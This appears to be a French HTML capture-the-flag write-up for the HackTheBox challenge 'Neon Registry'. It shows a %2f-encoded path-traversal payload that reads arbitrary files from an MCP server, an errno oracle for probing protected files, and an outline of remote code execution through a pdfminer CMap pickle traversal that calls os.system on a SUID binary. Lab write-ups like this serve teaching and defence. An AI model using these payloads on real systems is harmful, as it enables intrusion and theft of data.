@@ -1,0 +1,615 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Neon Registry</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">MCP / JSON-RPC · LFI → RCE</div>
+    <h1>Neon <span class="hl">Registry</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>HackTheBox</strong></span>
+      <span class="meta-item">Category <strong>MCP (Model-Context Protocol)</strong></span>
+      <span class="meta-item">Cible <strong>154.57.164.64:37849</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Un serveur <strong>MCP</strong> (Model-Context Protocol) est exposé en <strong>HTTP</strong> —
+      serveur <em>neo-yokado-oracle</em>, thème « SHOGUNTECH INDUSTRIES ». Objectif : inspecter le
+      service, trouver des failles, provoquer des erreurs, extraire des données cachées, et aller
+      jusqu'à la compromission finale (flag). Le MCP parle <strong>JSON-RPC 2.0</strong> ; le
+      front mentionne l'endpoint <code>/mcp</code> en transport Streamable&nbsp;HTTP/SSE.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    La compromission enchaîne une <strong>LFI par path traversal</strong> dans une resource MCP, puis
+    une <strong>RCE</strong> via une vieille version de <code>pdfminer.six</code>. Aucune faille mémoire :
+    le premier défaut est une normalisation d'URI contournable (<code>%2f</code>), le second est le
+    chargement d'un <code>pickle</code> arbitraire déclenché par traversal de CMap lors de la conversion PDF.
+  </p>
+
+  <ol class="step-list">
+    <li><strong>LFI (lecture en tant que <code>www</code>)</strong> — la resource
+        <code>registry://jobs/{resource_file}</code> ouvre <code>jobs_dir / resource_file</code> sans
+        sanitation ; en encodant les <code>/</code> en <code>%2f</code> on lit des fichiers arbitraires
+        (<code>/etc/passwd</code>, tout le code source).</li>
+    <li><strong>Flag localisé mais protégé</strong> — le flag est <code>/root/flag.txt</code>
+        (root-owned, <code>/root</code> en 700). Le process tourne en <code>www</code> (uid 1000,
+        <code>CapEff=0</code>) : la LFI seule ne suffit pas.</li>
+    <li><strong>RCE → élévation</strong> — <code>upload_resume</code> + traversal de CMap dans
+        <code>pdfminer.six</code> chargent un <code>pickle</code> contrôlé (exécution de code), qui
+        appelle <code>/readflag</code> (SUID root) pour écrire le flag dans un emplacement lisible par
+        <code>www</code>, relu par LFI.</li>
+  </ol>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>Le flag résume le parcours : <strong>m1n1ng my w4y 1n70 mcP</strong> — « se frayer un chemin
+    minier jusque dans le MCP », de la lecture arbitraire à la RCE racine.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <p>
+    <code>GET /</code> renvoie une page HTML (uvicorn/Python) qui annonce l'endpoint MCP <code>/mcp</code>
+    en transport <strong>Streamable HTTP/SSE</strong>, le serveur <code>neo-yokado-oracle</code> et le
+    thème « SHOGUNTECH INDUSTRIES ». Le handshake se fait par <code>initialize</code> en JSON-RPC sur
+    <code>/mcp</code>.
+  </p>
+
+  <h3>Rappels MCP — surface JSON-RPC</h3>
+
+<div class="code-block"><span class="comment"># Transports HTTP (MCP = JSON-RPC 2.0)</span>
+SSE             : /sse <span class="comment">(GET, flux)</span> + /messages <span class="comment">(POST)</span>
+Streamable HTTP : /mcp <span class="comment">(POST, Accept: application/json + text/event-stream)</span>
+
+<span class="comment"># Méthodes utiles pour énumérer la surface cachée</span>
+initialize
+tools/list          tools/call
+resources/list      resources/read      resources/templates/list
+prompts/list        prompts/get</div>
+
+  <div class="callout info">
+    <span class="callout-icon">🎯</span>
+    <span>Pistes d'attaque sur un MCP mal déployé : tools/resources/prompts cachés, injection d'arguments
+    dans un tool (command injection, path traversal, SSRF, SQLi), lecture de ressources sensibles, et
+    messages d'erreur verbeux qui fuient des infos.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ VULN ══ -->
+  <h2 class="w2">Vulnérabilité — Path traversal / LFI</h2>
+
+  <p>
+    La resource <code>registry://jobs/{resource_file}</code> est vulnérable. Les <code>..</code> littéraux
+    sont normalisés / collapsés par le parseur d'URI et donc bloqués. Le contournement :
+    <strong>encoder les <code>/</code> en <code>%2f</code></strong>. Le template ne matche qu'un seul
+    segment ; le handler décode ensuite la valeur et ouvre le chemin → lecture arbitraire.
+  </p>
+
+<div class="code-block"><span class="comment"># .. littéraux => normalisés/collapsés par le parseur d'URI (bloqués)</span>
+<span class="comment"># Bypass : encoder les '/' en %2f (template = 1 seul segment, décodé côté handler)</span>
+
+registry://jobs/..%2f..%2f..%2f..%2fetc%2fpasswd
+  <span class="comment">-&gt; contenu de /etc/passwd (Alpine, user www uid 1000, home /home/www)</span></div>
+
+  <p>
+    Côté serveur, <code>get_job_details</code> ouvre <code>jobs_dir / resource_file</code>
+    <strong>sans aucune sanitation</strong> → LFI. À l'inverse, <code>upload_resume</code> /
+    <code>get_resume</code> sanitisent le filename (basename + regex) : pas de traversal en écriture.
+  </p>
+
+  <div class="callout tip">
+    <span class="callout-icon">🐛</span>
+    <span><strong>Oracle d'erreurs :</strong> <code>get_job_details</code> logge l'exception vers le client
+    via <code>ctx.debug</code>, transmise en notification <code>notifications/message</code> (1ère ligne
+    <code>data:</code> du flux SSE). On distingue ainsi <code>FileNotFoundError</code> /
+    <code>PermissionError</code> / <code>IsADirectoryError</code> et on voit le chemin résolu — idéal pour
+    confirmer l'existence d'un fichier protégé.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT 1 ══ -->
+  <h2 class="w3">Exploitation — Étape 1 : LFI arbitraire & cartographie du flag</h2>
+  <h3>Analyse du code source (obtenu par LFI)</h3>
+
+<div class="code-block">/app/app.py         <span class="comment">FastAPI + FastMCP monté sur /mcp, port 1337, middleware log</span>
+/app/mcp_server.py  get_job_details -&gt; open(jobs_dir / resource_file)   <span class="comment"># LFI</span>
+                    upload_resume / get_resume -&gt; filename sanitizé (basename+regex)
+                    job_apply -&gt; <span class="keyword">aucun LLM</span>, insère juste status <span class="string">'Approved'</span>
+/app/config.py      BASE_PATH=/app  jobs=/app/jobs  resumes=/app/neon_resume_uploads
+                    generate_secret() défini mais inutilisé   <span class="comment"># leurre</span>
+/app/db.py          seed SQLite -&gt; pas de flag, pas d'admin caché
+/app/mcp_logger.py  logge chaque body POST dans /logs/nginx-access.log</div>
+
+  <div class="callout info">
+    <span class="callout-icon">🪤</span>
+    <span>Faux indices : <code>job_apply</code> n'appelle <strong>aucun LLM</strong> (il insère juste
+    <code>status='Approved'</code>) → la piste « prompt injection de l'Oracle » est un leurre, tout comme
+    <code>generate_secret()</code>, défini mais jamais utilisé.</span>
+  </div>
+
+  <h3>Localisation du flag — oracle sur errno</h3>
+
+  <p>
+    <code>/etc/supervisord.conf</code> montre que supervisord tourne en root, mais le programme
+    <code>mcp-server</code> est lancé en <code>user=www / group=www</code> (uid 1000) ;
+    <code>HOME=/root</code> n'était qu'un reliquat d'environ non réinitialisé. En sondant les chemins via
+    l'oracle d'erreurs :
+  </p>
+
+<div class="code-block">/root/flag.txt      -&gt; [Errno <span class="number">13</span>] Permission denied   <span class="comment"># existe, root-owned, /root en 700</span>
+/home/www/flag.txt  -&gt; [Errno <span class="number">2</span>]  No such file         <span class="comment"># absent</span>
+/flag.txt           -&gt; [Errno <span class="number">2</span>]  ENOENT
+/app/flag.txt       -&gt; [Errno <span class="number">2</span>]  ENOENT
+
+<span class="comment"># /proc/self/status</span>
+Uid: <span class="number">1000</span> (www)   Gid: <span class="number">1000</span>   Groups: <span class="number">1000</span>   CapEff: <span class="number">0</span>   <span class="comment"># aucune capability</span></div>
+
+  <p>
+    Bilan intermédiaire : seul <code>/root/flag.txt</code> existe (root, <code>EACCES</code>).
+    <code>/proc/mounts</code> ne révèle aucun secret k8s monté, et <code>/logs/nginx-access.log</code> ne
+    contient que mes propres requêtes de recon. La LFI arbitraire en <code>www</code> est confirmée, mais
+    le flag exige root : il faut une <strong>élévation</strong>.
+  </p>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Le <strong>batching JSON-RPC</strong> n'est pas supporté : poster un tableau renvoie
+    <code>400</code> (ce FastMCP attend un objet unique). Chaque lecture = une requête.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT 2 ══ -->
+  <h2 class="w4">Exploitation — Étape 2 : RCE pdfminer & capture du flag</h2>
+  <h3>Chaîne pdfminer CMap pickle traversal → /readflag</h3>
+
+  <p>
+    Le process est <code>www</code>, le flag est <code>/root/flag.txt</code>, et l'élévation passe par
+    <code>/readflag</code> (SUID root). <code>get_resume</code> lance <code>pdf2txt.py</code> ; la version
+    ancienne de <code>pdfminer.six</code> charge une CMap via <code>pickle.loads</code>, et le nom de CMap
+    (champ <code>/Encoding</code> d'une police Type0) permet un traversal vers un pickle contrôlé.
+  </p>
+
+<div class="code-block"><span class="number">1</span>. upload_resume  -&gt; écrit /app/neon_resume_uploads/&lt;ctrl&gt; <span class="comment">(nom sanitizé, contenu libre)</span>
+<span class="number">2</span>. get_resume     -&gt; pdf2txt.py <span class="comment">(pdfminer.six ancien, pickle)</span>
+      PDF police Type0, /Encoding = CMap traversante :
+        <span class="string">..#2F</span> * N  +  <span class="string">app#2Fneon_resume_uploads#2Fevil</span>
+      =&gt; pickle.loads(/app/neon_resume_uploads/evil.pickle.gz)   <span class="comment"># RCE</span>
+<span class="number">3</span>. pickle __reduce__ -&gt; os.system(<span class="string">"/readflag &gt; /app/neon_resume_uploads/pwned"</span>)
+      <span class="comment">(/readflag SUID root lit /root/flag.txt)</span>
+<span class="number">4</span>. LFI lit /app/neon_resume_uploads/pwned   =&gt; FLAG</div>
+
+  <div class="callout info">
+    <span class="callout-icon">🩹</span>
+    <span>Le <code>pdfminer</code> récent (&ge; 2025, format JSON + garde <code>realpath</code>) corrige la
+    faille ; le serveur utilise une version vulnérable.</span>
+  </div>
+
+  <h3>Déroulé final & récupération du flag</h3>
+
+  <p>Chaîne confirmée sur l'instance <code>154.57.164.74:42757</code> :</p>
+
+<div class="code-block">upload evil.pickle.gz -&gt; upload exploit.pdf
+  -&gt; registry://resume <span class="comment">(pdf2txt -&gt; pdfminer CMap pickle traversal -&gt; RCE -&gt; /readflag)</span>
+  -&gt; LFI lit pwned
+  -&gt; <span class="string">HTB{m1n1ng_my_w4y_1n70_mcP}</span></div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé de la kill-chain</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Reconnaissance</td>
+      <td><span class="badge blue">MCP /mcp — énumération JSON-RPC</span></td>
+      <td>Resources &amp; tools identifiés</td>
+    </tr>
+    <tr>
+      <td>LFI</td>
+      <td><span class="badge blue">path traversal — bypass %2f</span></td>
+      <td>Lecture arbitraire en <span class="badge green">www</span></td>
+    </tr>
+    <tr>
+      <td>Localisation flag</td>
+      <td><span class="badge blue">oracle errno via ctx.debug</span></td>
+      <td>/root/flag.txt existe mais <span class="badge red">EACCES</span></td>
+    </tr>
+    <tr>
+      <td>RCE / élévation</td>
+      <td><span class="badge blue">pdfminer CMap pickle traversal</span></td>
+      <td>os.system -&gt; /readflag SUID root -&gt; flag</td>
+    </tr>
+  </table>
+
+  <!-- ══ FLAG ══ -->
+  <div class="flag-box">
+    <div class="flag-label">✓ Flag capturé</div>
+    <div class="flag-value">HTB{<span class="word">m1n1ng_my_w4y_1n70_mcP</span>}</div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Fichiers &amp; notes clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Élément</th><th>Rôle</th></tr>
+    <tr><td><code>registry://jobs/{resource_file}</code></td><td>Resource LFI (bypass <code>%2f</code>) — lecture arbitraire en <code>www</code></td></tr>
+    <tr><td><code>/app/mcp_server.py</code></td><td><code>get_job_details</code> sans sanitation (LFI) ; <code>upload_resume</code>/<code>get_resume</code> sanitisés ; <code>job_apply</code> sans LLM (leurre)</td></tr>
+    <tr><td><code>/root/flag.txt</code></td><td>Emplacement réel du flag (root-owned, <code>/root</code> 700 → inaccessible à <code>www</code>)</td></tr>
+    <tr><td><code>/readflag</code></td><td>Binaire SUID root utilisé pour lire le flag après RCE</td></tr>
+    <tr><td><code>~/Downloads/neon-exploit/</code></td><td>Exploit : <code>gen.py</code>, <code>evil_b64.txt</code>, <code>pdf_b64.txt</code> (pickle + PDF malveillant)</td></tr>
+    <tr><td><code>/app/config.py</code> · <code>generate_secret()</code></td><td>Leurres : pas de flag en base, secret généré jamais utilisé, piste « prompt injection » fausse</td></tr>
+  </table>
+
+  <div class="callout tip">
+    <span class="callout-icon">📌</span>
+    <span>Statut historique : la LFI seule a d'abord été mise en pause (flag root inaccessible en lecture) ;
+    la RCE <code>pdfminer</code> a ensuite été validée en local puis rejouée sur instance relancée pour
+    capturer le flag.</span>
+  </div>
+
+  <hr>
+
+</div>
+</body>
+</html>
